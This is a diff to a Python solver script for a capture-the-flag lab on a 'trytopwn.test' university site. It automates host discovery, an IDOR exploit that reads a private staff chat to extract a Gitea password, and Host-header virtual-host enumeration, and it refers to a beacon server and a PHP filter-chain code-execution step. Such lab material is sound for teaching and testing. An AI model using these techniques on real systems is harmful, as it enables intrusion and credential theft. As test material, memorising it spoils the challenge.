@@ -19,8 +19,9 @@ import requests
 from openpyxl import Workbook
 
 DOMAIN = "trytopwn.test"
-PORTAL = "http://portal.guardian." + DOMAIN
-GITEA = "http://gitea.guardian." + DOMAIN
+LANDING = "http://guardian"
+PORTAL = ""
+GITEA = ""
 LANDING_REPO = "guardian." + DOMAIN
 PORTAL_REPO = "portal.guardian." + DOMAIN
 FLAGS = json.loads(Path("/tests/manifest.json").read_text())["flags"]
@@ -94,6 +95,90 @@ def make_attacker_xlsx(path: Path) -> None:
     original.unlink()
 
 
+def discover_portal() -> str:
+    response = requests.get(LANDING + "/", timeout=15)
+    check(response.status_code == 200, "player opens the only supplied landing-page hostname")
+    match = re.search(
+        r"""href=["'](http://portal\.guardian\.trytopwn\.test/login\.php)["']""",
+        response.text,
+        re.IGNORECASE,
+    )
+    check(match is not None, "landing page reveals the Student Portal hostname through its real link")
+    return "http://portal.guardian." + DOMAIN
+
+
+def discover_staff_chat_ids(student: requests.Session) -> tuple[str, str]:
+    directory = student.get(PORTAL + "/student/chat.php", timeout=15)
+    check(directory.status_code == 200 and "Directory" in directory.text,
+          "player opens the authenticated student contact directory")
+    contacts = {}
+    own_contact_ids = set()
+    pattern = re.compile(
+        r'<li>.*?<strong>(.*?)</strong>.*?<small>(.*?)</small>.*?<a href="([^"]+)"',
+        re.IGNORECASE | re.DOTALL,
+    )
+    for full_name, identity, href in pattern.findall(directory.text):
+        values = parse_qs(urlsplit(html.unescape(href)).query)
+        own_ids = values.get("chat_users[0]", [])
+        contact_ids = values.get("chat_users[1]", [])
+        if len(own_ids) != 1 or len(contact_ids) != 1:
+            continue
+        own_contact_ids.add(own_ids[0])
+        username = identity.split("·", 1)[0].strip().lower()
+        if full_name.strip().lower() == "guardian administrator" or username == "admin":
+            contacts["admin"] = contact_ids[0]
+        if full_name.strip().lower() == "jamil enockson" or username == "jamil.enockson":
+            contacts["jamil"] = contact_ids[0]
+    admin_id, jamil_id = contacts.get("admin"), contacts.get("jamil")
+    check(bool(admin_id and jamil_id and admin_id != jamil_id),
+          "contact directory identifies the administrator and Jamil by visible names")
+    check(len(own_contact_ids) == 1 and next(iter(own_contact_ids)) not in {admin_id, jamil_id},
+          "directory links consistently identify the authenticated student separately from staff IDs")
+    check(admin_id.isdigit() and jamil_id.isdigit(),
+          "staff conversation IDs are extracted from directory links, not assumed")
+    return admin_id, jamil_id
+
+
+def read_staff_conversation(student: requests.Session) -> requests.Response:
+    admin_id, jamil_id = discover_staff_chat_ids(student)
+    response = student.get(
+        PORTAL + "/student/chat.php",
+        params={"chat_users[0]": admin_id, "chat_users[1]": jamil_id},
+        timeout=15,
+    )
+    check(response.status_code == 200 and FLAGS["chat_idor"] in response.text,
+          "player reads the administrator-to-Jamil conversation using discovered contact IDs")
+    return response
+
+
+def discover_gitea_host(student: requests.Session) -> str:
+    chat = read_staff_conversation(student)
+    check(
+        chat.status_code == 200 and "password for Gitea:" in chat.text,
+        "private chat identifies Gitea as the next internal service",
+    )
+    candidates = ["git", "repo", "code", "gitea"]
+    matches = []
+    for label in candidates:
+        hostname = label + ".guardian." + DOMAIN
+        response = requests.get(
+            LANDING + "/user/login",
+            headers={"Host": hostname},
+            timeout=15,
+        )
+        if (
+            response.status_code == 200
+            and "Sign In" in response.text
+            and "Guardian University Development" in response.text
+        ):
+            matches.append(hostname)
+    check(
+        matches == ["gitea.guardian." + DOMAIN],
+        "HTTP Host enumeration identifies the real Gitea virtual host from the chat clue",
+    )
+    return "http://" + matches[0]
+
+
 def login_student() -> requests.Session:
     student = requests.Session()
     response = student.post(
@@ -108,15 +193,13 @@ def login_student() -> requests.Session:
 
 
 def recover_gitea_password(student: requests.Session) -> str:
+    admin_id, jamil_id = discover_staff_chat_ids(student)
     chat = student.get(
         PORTAL + "/student/chat.php",
-        params={"chat_users[0]": "1", "chat_users[1]": "2"},
+        params={"chat_users[0]": admin_id, "chat_users[1]": jamil_id},
         timeout=15,
     )
-    check(
-        chat.status_code == 200 and FLAGS["chat_idor"] in chat.text,
-        "player retrieves the exact Chat IDOR Flag",
-    )
+
     match = re.search(r"password for Gitea:\s*([^<\s]+)", chat.text, re.IGNORECASE)
     check(match is not None, "chat IDOR discloses the staff Gitea credential")
     return match.group(1)
@@ -299,9 +382,12 @@ def obtain_web_identity_flag(admin: requests.Session) -> None:
     check(True, "PHP filter-chain include executes as www-data and returns the exact Web Flag")
 
 def main() -> None:
+    global PORTAL, GITEA
     server = start_beacon()
     try:
+        PORTAL = discover_portal()
         student = login_student()
+        GITEA = discover_gitea_host(student)
         gitea_password = recover_gitea_password(student)
         lecturer = recover_lecturer_session(student)
         admin = create_admin_through_browser_review(lecturer, gitea_password)
